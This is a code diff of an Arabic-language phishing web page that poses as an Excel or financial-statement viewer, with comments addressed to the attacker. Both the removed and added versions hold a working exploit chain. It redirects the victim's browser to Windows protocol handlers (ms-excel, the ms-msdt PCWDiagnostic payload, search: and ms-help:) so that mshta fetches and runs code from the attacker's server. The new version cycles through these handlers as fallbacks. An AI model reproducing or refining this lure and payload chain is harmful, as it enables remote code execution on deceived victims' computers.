@@ -2,51 +2,58 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>نظام المزامنة السحابية</title>
+    <title>معاينة الملف المالي</title>
     <style>
-        body { background-color: #f4f4f7; font-family: 'Segoe UI', Tahoma, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card { background: white; padding: 40px; border-radius: 15px; box-shadow: 0 15px 35px rgba(0,0,0,0.1); text-align: center; max-width: 450px; border-bottom: 5px solid #217346; }
-        .excel-logo { width: 80px; margin-bottom: 20px; }
-        h2 { color: #217346; font-size: 22px; margin-bottom: 10px; }
-        p { color: #555; font-size: 15px; line-height: 1.7; margin-bottom: 30px; }
-        .btn-connect { background: #217346; color: white; border: none; padding: 14px 40px; font-size: 16px; font-weight: bold; border-radius: 5px; cursor: pointer; transition: 0.3s; box-shadow: 0 4px 6px rgba(33, 115, 70, 0.2); }
-        .btn-connect:hover { background: #1a5a37; transform: translateY(-2px); }
-        .status-bar { margin-top: 25px; font-size: 12px; color: #888; border-top: 1px solid #eee; padding-top: 15px; }
+        body { background: #1e1e1e; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 2px solid #444; padding: 30px; display: inline-block; border-radius: 15px; background: #2d2d2d; }
+        .loader { border: 5px solid #f3f3f3; border-top: 5px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; display:none; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        button { background: #0078d4; color: white; border: none; padding: 15px 40px; font-size: 18px; cursor: pointer; border-radius: 5px; }
+        .msg { color: #aaa; font-size: 13px; margin-top: 20px; }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <img src="https://upload.wikimedia.org/wikipedia/commons/7/7f/Microsoft_Office_Excel_%282019%E2%80%93present%29.svg" class="excel-logo" alt="Excel Logo">
-    <h2>تحديث بيانات كشف الحساب</h2>
-    <p>لإتمام عملية عرض "ملف الاستيتمنت" الخاص بك، يجب مزامنة جهازك مع السيرفر الرئيسي. يرجى الضغط على الزر والموافقة على طلب النظام.</p>
-    
-    <button class="btn-connect" onclick="initiateTunnel()">مزامنة واتصال الآن</button>
-
-    <div class="status-bar">
-        جاري الاستعداد للاتصال عبر منفذ: 8888 <br>
-        الحالة: في انتظار موافقة المستخدم
-    </div>
+<div class="box">
+    <h2>جاري تحضير ملف الاستيتمنت...</h2>
+    <p>اضغط على "عرض الملف" للمزامنة والفتح</p>
+    <div id="loader" class="loader"></div>
+    <button id="btn" onclick="startChain()">عرض الملف الآن</button>
+    <p class="msg" id="status">الحالة: جاهز للإرسال</p>
 </div>
 
 <script>
-function initiateTunnel() {
-    // رابط سيرفر الـ Python الخاص بك الذي سيستقبل الاتصال
-    const serverURL = "http://127.0.0.1:8888";
+    let attempt = 0;
+    const serverIP = "http://127.0.0.1:8888"; // سيرفرك
 
-    // التكتيك: استخدام بروتوكول الأوفيس للالتفاف على الـ MSDT والـ Passkey
-    // هذا سيفتح نافذة تسأل: "هل تريد السماح بفتح تطبيق خارجي؟" 
-    // بمجرد الضغط على "نعم"، سيقوم الويندوز بتشغيل mshta للرابط الخاص بك
-    const payload = "ms-excel:ofv|u||arguments|mshta " + serverURL;
+    function startChain() {
+        attempt++;
+        const status = document.getElementById('status');
+        const loader = document.getElementById('loader');
+        loader.style.display = "block";
 
-    // تشغيل الهجوم
-    window.location.href = payload;
-
-    // FALLBACK: إذا لم يستجب البروتوكول الأول، نحاول عبر بروتوكول المساعدة
-    setTimeout(() => {
-        window.location.href = "ms-help://search/?cmd=mshta " + serverURL;
-    }, 1500);
-}
+        if (attempt === 1) {
+            status.innerText = "محاولة الفتح عبر (Excel Protocol)...";
+            // المحاولة الأولى: أوفيس (أقلهم إزعاجاً)
+            window.location.href = "ms-excel:ofv|u||arguments|mshta " + serverIP;
+        } 
+        else if (attempt === 2) {
+            status.innerText = "محاولة المزامنة عبر (System Diagnostic)...";
+            // المحاولة الثانية: MSDT (لو مفيش أوفيس)
+            window.location.href = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/mshta.exe&IT_LaunchMethod=ShellExecute&IT_SelectProgram=NotListed&IT_BrowseForFile=${serverIP}"`;
+        } 
+        else if (attempt === 3) {
+            status.innerText = "محاولة الربط عبر (Windows Search)...";
+            // المحاولة الثالثة: البحث (لو كله فشل)
+            window.location.href = "search:query=cmd.exe&crumb=location:C%3A%5CWindows%5CSystem32&";
+        } 
+        else {
+            status.innerText = "برجاء السماح بالوصول من نافذة المتصفح أعلاه...";
+            // المحاولة الأخيرة: بروتوكول المساعدة
+            window.location.href = "ms-help://search/?cmd=mshta " + serverIP;
+            attempt = 0; // إعادة الدورة
+        }
+    }
 </script>
 
 </body>
